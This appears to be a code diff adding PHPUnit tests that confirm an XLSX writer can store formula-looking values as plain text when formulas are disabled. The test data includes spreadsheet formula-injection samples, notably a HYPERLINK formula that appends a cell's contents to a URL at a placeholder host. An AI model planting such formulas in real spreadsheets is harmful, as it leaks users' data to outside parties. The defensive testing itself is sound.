@@ -358,6 +358,57 @@ class WriterTest extends \PHPUnit\Framework\TestCase
     }
 
     /**
+     * @dataProvider formulaLookingValueProvider
+     */
+    public function testFormulasCanBeTurnedOff(array $headerTypes, string $value): void
+    {
+        $this->writer->setFormulasEnabled(false);
+        if ($headerTypes) {
+            $this->writer->writeSheetHeader('Sheet1', $headerTypes, ['suppress_row' => true]);
+        }
+        $this->writer->writeSheetRow('Sheet1', [$value]);
+
+        $sheetXml = $this->getSheetXml();
+
+        $this->assertStringNotContainsString('<f>', $sheetXml);
+        preg_match('/<c r="A1" s="\d+" t="inlineStr"><is><t>(.*?)<\/t><\/is><\/c>/', $sheetXml, $matches);
+        $this->assertSame(htmlspecialchars($value, ENT_QUOTES | ENT_XML1), $matches[1] ?? null);
+    }
+
+    public static function formulaLookingValueProvider(): array
+    {
+        return [
+            'untyped column' => [[], '=SUM(1,2)'],
+            'string column' => [['name' => 'string'], '=HYPERLINK("https://example.com/?d="&A2,"Details")'],
+            'numeric column' => [['amount' => '0'], '=1+1'],
+            'image' => [[], '=IMAGE("https://example.com/a.png")'],
+            'only the sign' => [[], '='],
+        ];
+    }
+
+    public function testFormulasAreWrittenByDefault(): void
+    {
+        $this->writer->writeSheetHeader('Sheet1', ['name' => 'string'], ['suppress_row' => true]);
+        $this->writer->writeSheetRow('Sheet1', ['=SUM(1,2)']);
+
+        preg_match('/<c r="A1" s="\d+" t="s"><f>(.*?)<\/f><\/c>/', $this->getSheetXml(), $matches);
+        $this->assertSame('SUM(1,2)', $matches[1] ?? null);
+    }
+
+    public function testFormulasCanBeTurnedBackOn(): void
+    {
+        $this->writer->setFormulasEnabled(false);
+        $this->writer->writeSheetRow('Sheet1', ['=SUM(1,2)']);
+        $this->writer->setFormulasEnabled(true);
+        $this->writer->writeSheetRow('Sheet1', ['=SUM(3,4)']);
+
+        $sheetXml = $this->getSheetXml();
+
+        $this->assertStringContainsString('<is><t>=SUM(1,2)</t></is>', $sheetXml);
+        $this->assertStringContainsString('<f>SUM(3,4)</f>', $sheetXml);
+    }
+
+    /**
      * @dataProvider borderStyleProvider
      */
     public function testBorderStyles(array $style, string $expectedSides): void
@@ -391,6 +442,20 @@ class WriterTest extends \PHPUnit\Framework\TestCase
             'unknown style' => [['border' => 'left,right', 'border-style' => 'bogus'], 'left:hair right:hair top:- bottom:-'],
             'style given as an array' => [['border' => 'left,right', 'border-style' => ['thin', 'thick']], 'left:hair right:hair top:- bottom:-'],
         ];
+    }
+
+    private function getSheetXml(): string
+    {
+        $fileName = $this->getTmpFileName();
+        $this->writer->writeToFile($fileName);
+
+        $zip = new ZipArchive();
+        $zip->open($fileName);
+        $sheetXml = $zip->getFromName('xl/worksheets/sheet1.xml');
+        $zip->close();
+        unlink($fileName);
+
+        return $sheetXml;
     }
 
     private function getTmpFileName(): string
